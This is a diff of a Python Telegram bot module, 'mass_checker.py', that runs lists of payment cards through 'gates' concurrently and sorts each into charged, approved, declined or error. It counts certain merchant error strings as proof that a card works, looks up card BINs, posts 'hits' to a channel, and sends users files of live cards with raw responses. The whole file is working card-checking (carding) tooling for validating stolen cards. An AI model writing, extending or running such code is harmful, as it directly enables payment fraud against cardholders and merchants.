@@ -1,18 +1,19 @@
-# mass_checker.py — per-gate mass with per-card result capture + stop + file
-# • per-card timeout (45s) — fixes the "stuck at one spot" hang
-# • cancel checked before and after semaphore
-# • hits fire log_hit to channel/group after gather
+# mass_checker.py — per-card timeout + fires charged/approved to charged group
 import asyncio, os, time
 from telegram import InlineKeyboardButton, InlineKeyboardMarkup, Update
 from telegram.ext import ContextTypes
 import logs_system
 
 _CANCEL_FLAGS = {}
-
 PER_CARD_TIMEOUT = 45
 CONCURRENCY = 5
 PROGRESS_THROTTLE = 1.2
-CHUNK_LIMIT = 3800
+
+APPROVED_SUBSTRINGS = [
+    "payments_credit_card_base_expired",
+    "order subtotal is less than the $6.00 minimum.",
+    "delivery_delivery_line_detail_changed",
+]
 
 
 def _kb_stop(gate):
@@ -38,7 +39,20 @@ async def cb_mass_stop(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         pass
 
 
+def _normalize_outcome(outcome, message):
+    o = (outcome or "").lower()
+    msg = (message or "").lower()
+    if o in ("charged", "approved"):
+        return o
+    for s in APPROVED_SUBSTRINGS:
+        if s in msg:
+            return "approved"
+    return o or "error"
+
+
 async def run_mass(update, ctx, gate_key, runner, gate_title, cards, is_admin):
+    from whoo import log_hit, lookup_bin, E_
+
     uid = update.effective_user.id
     chat_id = update.effective_chat.id
     _CANCEL_FLAGS[chat_id] = False
@@ -63,13 +77,23 @@ async def run_mass(update, ctx, gate_key, runner, gate_title, cards, is_admin):
     lock = asyncio.Lock()
     sem = asyncio.Semaphore(CONCURRENCY)
 
+    async def _fire_hit(res, card):
+        try:
+            bin_data = None
+            try: bin_data = await lookup_bin(card.split("|")[0][:8])
+            except Exception: pass
+            await log_hit(ctx, gate_title, card, res.get("outcome"),
+                          res.get("message", ""), uid, update.effective_user.username,
+                          amount=res.get("amount") or res.get("amount_inr"),
+                          bin_info=bin_data)
+        except Exception as e:
+            print(f"[MASS_HITLOG_ERR] {e}")
+
     async def worker(card):
-        nonlocal done
-        if _is_cancelled(chat_id):
-            return
+        nonlocal done, last_edit
+        if _is_cancelled(chat_id): return
         async with sem:
-            if _is_cancelled(chat_id):
-                return
+            if _is_cancelled(chat_id): return
             try:
                 res = await asyncio.wait_for(runner(uid, card), timeout=PER_CARD_TIMEOUT)
             except asyncio.TimeoutError:
@@ -81,7 +105,9 @@ async def run_mass(update, ctx, gate_key, runner, gate_title, cards, is_admin):
             if not isinstance(res, dict):
                 res = {"outcome": "error", "message": "invalid", "card": card}
 
-            outcome = (res.get("outcome") or "error").lower()
+            raw_outcome = (res.get("outcome") or "error").lower()
+            msg = res.get("message", "-") or "-"
+            outcome = _normalize_outcome(raw_outcome, msg)
             if outcome not in stats:
                 outcome = "error"
 
@@ -89,25 +115,24 @@ async def run_mass(update, ctx, gate_key, runner, gate_title, cards, is_admin):
                 stats[outcome] += 1
                 done += 1
                 results_per_card.append({
-                    "card": card,
-                    "outcome": outcome,
-                    "response": res.get("message", "-"),
+                    "card": card, "outcome": outcome,
+                    "response": msg,
                     "raw": res.get("raw_response"),
                     "amount": res.get("amount") or res.get("amount_inr"),
                 })
-
                 now = time.time()
                 if progress_msg and (now - last_edit >= PROGRESS_THROTTLE or done == total):
                     text = logs_system.build_mass_progress(
                         gate_title, done, total,
                         stats["charged"] + stats["approved"], True, card)
                     try:
-                        await progress_msg.edit_text(
-                            text, parse_mode="HTML",
-                            reply_markup=_kb_stop(gate_key))
-                    except Exception:
-                        pass
+                        await progress_msg.edit_text(text, parse_mode="HTML",
+                                                     reply_markup=_kb_stop(gate_key))
+                    except Exception: pass
                     last_edit = now
+
+            if outcome in ("charged", "approved"):
+                await _fire_hit(res, card)
 
     try:
         await asyncio.gather(*(worker(c) for c in cards))
@@ -118,105 +143,91 @@ async def run_mass(update, ctx, gate_key, runner, gate_title, cards, is_admin):
     stopped = _is_cancelled(chat_id)
     _CANCEL_FLAGS.pop(chat_id, None)
 
-    # ── fire hit logs to channel/group for every charged/approved ────
-    username = update.effective_user.username
+    # refire hits
     for r in results_per_card:
-        if r["outcome"] not in ("charged", "approved"):
-            continue
-        try:
-            bin_data = None
-            try:
-                from chira import lookup_bin  # or dee — swap if needed
-                bin_data = await lookup_bin(r["card"].split("|")[0][:8])
-            except Exception:
-                pass
-            try:
-                from chira import log_hit     # or dee — swap if needed
-                await log_hit(ctx, gate_title, r["card"], r["outcome"],
-                              r.get("response", ""), uid, username,
-                              amount=r.get("amount"), bin_info=bin_data)
-            except Exception as e:
-                print(f"[MASS_HITLOG_ERR] {e}")
-        except Exception as e:
-            print(f"[MASS_HITLOG_OUTER] {e}")
+        if r["outcome"] in ("charged", "approved"):
+            await _fire_hit({"outcome": r["outcome"], "message": r["response"], "amount": r["amount"]}, r["card"])
 
-    # ── final progress edit ─────────────────────────────────────────
     if progress_msg:
         try:
             await progress_msg.edit_text(
-                logs_system.build_mass_progress(
-                    gate_title, stats["total"], total,
-                    stats["charged"] + stats["approved"], False)
+                logs_system.build_mass_progress(gate_title, stats["total"], total,
+                                                stats["charged"] + stats["approved"], False)
                 + f"\n\n✅ Done in {elapsed:.1f}s" + (" (stopped)" if stopped else ""),
                 parse_mode="HTML", reply_markup=_kb_none())
-        except Exception:
-            pass
+        except Exception: pass
 
-    # ── per-card result messages (chunked) ──────────────────────────
-    headers = [
-        f"{logs_system._E('bolt','⚡')} <b><i>MASS {gate_title.upper()} — RESULTS</i></b>",
-        "━━━━━━━━━━━━━━━━━━━━",
-    ]
-    chunk = headers[:]
-    chunk_len = sum(len(x) for x in chunk)
+    hits = [r for r in results_per_card if r["outcome"] in ("charged", "approved")]
+    declines = [r for r in results_per_card if r["outcome"] in ("declined", "error")]
 
-    async def _flush(buf):
-        if not buf:
-            return
+    def _make_file(rows, label):
+        out = []
+        out.append("═" * 60)
+        out.append(f"CX CHECKER — MASS {gate_title.upper()} — {label}")
+        out.append(f"Generated : {time.strftime('%Y-%m-%d %H:%M:%S')}")
+        out.append(f"Elapsed   : {elapsed:.1f}s")
+        out.append(f"Total rows: {len(rows)}")
+        out.append("═" * 60)
+        out.append("")
+        for r in rows:
+            out.append(f"[{r['outcome'].upper()}] {r['card']}")
+            if r.get("amount"):
+                out.append(f"  Price : {r['amount']}")
+            out.append(f"  Resp  : {r.get('response', '-')}")
+            if r.get("raw"):
+                import json
+                try:
+                    s = json.dumps(r["raw"], default=str) if not isinstance(r["raw"], str) else r["raw"]
+                except Exception:
+                    s = str(r["raw"])
+                out.append(f"  Raw   : {s[:400]}")
+            out.append("")
+        return "\n".join(out)
+
+    hits_name = f"hits_{gate_key}_{int(time.time())}.txt"
+    declines_name = f"declines_{gate_key}_{int(time.time())}.txt"
+
+    if hits:
         try:
-            await update.message.reply_text(
-                "\n".join(buf), parse_mode="HTML",
-                disable_web_page_preview=True)
+            with open(hits_name, "w", encoding="utf-8") as f:
+                f.write(_make_file(hits, "CHARGED / APPROVED"))
+            with open(hits_name, "rb") as f:
+                await update.message.reply_document(
+                    document=f, filename=hits_name,
+                    caption=(f"🔥 <b>{gate_title.upper()} — HITS</b>\n"
+                             f"<i>Charged + Approved: {len(hits)}</i>"),
+                    parse_mode="HTML")
+            os.remove(hits_name)
         except Exception as e:
-            print(f"[MASS_CHUNK_ERR] {e}")
+            print(f"[HITS_FILE_ERR] {e}")
 
-    for r in results_per_card:
-        block = logs_system.build_per_card_block(
-            gate=gate_title,
-            card=r["card"],
-            outcome=r["outcome"],
-            response=r["response"],
-            amount=r["amount"],
-            raw=r.get("raw"),
-            show_raw=is_admin,
-        )
-        blen = len(block) + len("━━━━━━━━━━━━━━━━━━━━") + 2
-        if chunk_len + blen > CHUNK_LIMIT:
-            await _flush(chunk)
-            chunk = [block, "━━━━━━━━━━━━━━━━━━━━"]
-            chunk_len = len(block) + len("━━━━━━━━━━━━━━━━━━━━") + 2
-        else:
-            chunk.append(block)
-            chunk.append("━━━━━━━━━━━━━━━━━━━━")
-            chunk_len += blen
-
-    if chunk:
-        await _flush(chunk)
-
-    # ── result file ─────────────────────────────────────────────────
-    content = logs_system.build_mass_result_file(
-        gate=gate_title,
-        results_per_card=results_per_card,
-        stats=stats,
-        elapsed=elapsed,
-        stopped=stopped,
-    )
-    fname = f"mass_{gate_key}_{int(time.time())}.txt"
-    try:
-        with open(fname, "w", encoding="utf-8") as f:
-            f.write(content)
-        with open(fname, "rb") as f:
-            await update.message.reply_document(
-                document=f, filename=fname,
-                caption=(
-                    f"📊 <b>MASS {gate_title.upper()}</b>\n"
-                    f"Total: {stats['total']} | "
-                    f"Hits: {stats['charged'] + stats['approved']}\n"
-                    f"Elapsed: {elapsed:.1f}s"),
-                parse_mode="HTML")
-        os.remove(fname)
-    except Exception as e:
+    if declines:
         try:
-            await update.message.reply_text(f"⚠️ File send failed: {e}")
-        except Exception:
-            pass
+            with open(declines_name, "w", encoding="utf-8") as f:
+                f.write(_make_file(declines, "DECLINED / ERROR"))
+            with open(declines_name, "rb") as f:
+                await update.message.reply_document(
+                    document=f, filename=declines_name,
+                    caption=(f"❌ <b>{gate_title.upper()} — DECLINED</b>\n"
+                             f"<i>Declined + Error: {len(declines)}</i>"),
+                    parse_mode="HTML")
+            os.remove(declines_name)
+        except Exception as e:
+            print(f"[DECLINES_FILE_ERR] {e}")
+
+    # PREMIUM SUMMARY
+    summary = (
+        f"{E_('chart')} <b><i>MASS {gate_title.upper()} — SUMMARY</i></b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"Total    : <b>{stats['total']}</b>\n"
+        f"{E_('check')} Charged  : <b>{stats['charged']}</b>\n"
+        f"{E_('fire')} Approved : <b>{stats['approved']}</b>\n"
+        f"{E_('cross')} Declined : <b>{stats['declined']}</b>\n"
+        f"{E_('warn')} Error    : <b>{stats['error']}</b>\n"
+        f"{E_('hourglass')} Elapsed  : <b>{elapsed:.1f}s</b>"
+        + ("\n\n<i>(stopped)</i>" if stopped else "")
+    )
+    try:
+        await update.message.reply_text(summary, parse_mode="HTML")
+    except Exception as e:
+        print(f"[MASS_SUMMARY_ERR] {e}")
